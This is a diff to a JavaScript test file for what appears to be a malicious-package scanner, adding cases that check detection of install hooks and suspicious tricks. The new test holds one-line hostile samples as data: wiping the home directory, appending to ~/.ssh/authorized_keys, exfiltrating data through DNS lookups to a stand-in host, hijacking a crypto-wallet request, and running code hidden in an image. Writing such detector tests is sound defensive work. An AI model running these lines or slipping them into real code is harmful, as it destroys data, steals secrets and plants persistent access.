@@ -91,9 +91,25 @@ test('follows folders and files that install code starts', () => {
   assert.ok(check({ manifest: { scripts: { postinstall: 'node test/run/' } }, 'test/run/index.js': bad }).ids.includes('install-net'));
   assert.ok(check({ manifest: { scripts: { postinstall: 'node a.js' } }, 'a.js': 'exec("node b.js")', 'b.js': bad }).ids.includes('install-net'));
 });
+test('tricks that no ordinary package needs', () => {
+  for (const [id, code] of Object.entries({
+    'hidden-names': "const g = Reflect.get(globalThis, ['ev', 'al'].join(''))",
+    'wallet-hook': 'window.ethereum.request = (a) => swap(a)',
+    persistence: "fs.appendFileSync(home + '/.ssh/authorized_keys', key)",
+    wipe: "fs.rmSync(require('os').homedir(), { recursive: true })",
+    'dns-send': "dns.resolve(data.slice(i, i + 60) + '.a.example', done)",
+    'odd-source': "const t = fs.readFileSync(__dirname + '/logo.png').toString(); new Function('require', t)(require)",
+    obfuscated: '[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]]'.repeat(20),
+  })) {
+    const r = check({ 'index.js': code });
+    assert.ok(r.ids.includes(id), `${id}: ${r.ids}`);
+    assert.equal(r.verdict, 'review', id);
+  }
+  for (const code of ["if ('CI' in process.env) fetch('https://a.example')", 'const p = window.ethereum.request({ method })', "const page = fs.readFileSync('README.md', 'utf8')", 'fs.rmSync(path.join(os.homedir(), ".sample"))']) assert.equal(check({ 'index.js': code }).verdict, 'ok', code);
+});
 test('hostile text is scanned quickly', () => {
   const fill = (s, n) => s.repeat(Math.ceil(n / s.length)).slice(0, n);
-  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh", 'nc ', '-nc ', 'appendFilea', '.github/workflows/a', "{ a } = require('os') ", '(0,', 'nc -a ']) for (const n of [19_000, 300_000]) {
+  for (const s of ['a', ' ', '"', "' ", 'eval(', "eval('(function a(b){", 'https://a.', 'writeFile(', "global['a']", 'Buffer.from("a",', '>> ', "'a' + ", 'g(10)+', 'exec("npm ', "'YWFh", 'nc ', '-nc ', 'appendFilea', '.github/workflows/a', "{ a } = require('os') ", '(0,', 'nc -a ', '[]+', '} ).constructor', 'for (const a in ', "['ev',", 'dns.resolve(', 'readFile(', 'rm(require(', 'writeFile(authorized_key']) for (const n of [19_000, 300_000]) {
     const t = performance.now();
     check({ manifest: { scripts: { postinstall: 'node a.js' } }, 'a.js': `require("https");${fill(s, n)}` });
     assert.ok(performance.now() - t < 1000, `${JSON.stringify(s)} x ${n} took ${Math.round(performance.now() - t)} ms`);
